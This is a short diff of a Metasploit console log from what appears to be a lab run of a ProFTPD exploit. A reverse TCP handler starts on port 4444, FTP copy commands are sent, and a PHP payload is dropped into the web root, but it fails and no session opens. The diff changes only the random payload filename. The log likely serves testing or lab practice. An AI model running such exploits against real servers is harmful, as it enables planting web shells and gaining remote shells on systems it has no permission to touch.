@@ -7,9 +7,9 @@ resource (/tmp/p2/proftpd.rc)> run
 [*] Started reverse TCP handler on 192.168.56.10:4444 
 [*] 192.168.56.20:21 - 192.168.56.20:21 - Connected to FTP server
 [*] 192.168.56.20:21 - 192.168.56.20:21 - Sending copy commands to FTP server
-[*] 192.168.56.20:21 - Executing PHP payload /WQAwFz.php
+[*] 192.168.56.20:21 - Executing PHP payload /jDbDXAY.php
 [-] 192.168.56.20:21 - Exploit aborted due to failure: unknown: 192.168.56.20:21 - Failure executing payload
-[!] 192.168.56.20:21 - This exploit may require manual cleanup of '/var/www/html/WQAwFz.php' on the target
+[!] 192.168.56.20:21 - This exploit may require manual cleanup of '/var/www/html/jDbDXAY.php' on the target
 [*] Exploit completed, but no session was created.
 resource (/tmp/p2/proftpd.rc)> sleep 25
 resource (/tmp/p2/proftpd.rc)> sessions -l
